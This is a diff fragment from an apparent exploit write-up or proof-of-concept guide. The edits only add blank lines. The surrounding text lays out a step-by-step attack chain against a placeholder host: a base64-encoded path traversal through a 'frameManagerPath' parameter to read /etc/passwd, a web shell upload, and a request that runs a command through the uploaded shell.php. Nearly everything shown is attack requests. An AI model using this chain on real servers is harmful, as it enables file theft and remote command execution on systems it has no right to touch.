@@ -31,6 +31,7 @@ Host: target.example.com
 ```
 
 Confirm arbitrary file read:
+
 ```
 # Encode /etc/passwd: L2V0Yy9wYXNzd2Q=
 GET /page?frameManagerPath=L2V0Yy9wYXNzd2Q= HTTP/1.1
@@ -38,6 +39,7 @@ Host: target.example.com
 ```
 
 Upload web shell:
+
 ```
 POST /upload HTTP/1.1
 Host: target.example.com
@@ -55,6 +57,7 @@ Content-Type: application/octet-stream
 ```
 
 Reach shell through traversal:
+
 ```
 # Encode /wwwroot/uploads/shell.php: L3d3d3Jvb3QvdXBsb2Fkcy9zaGVsbC5waHA=
 GET /page?frameManagerPath=L3d3d3Jvb3QvdXBsb2Fkcy9zaGVsbC5waHA=&cmd=id HTTP/1.1
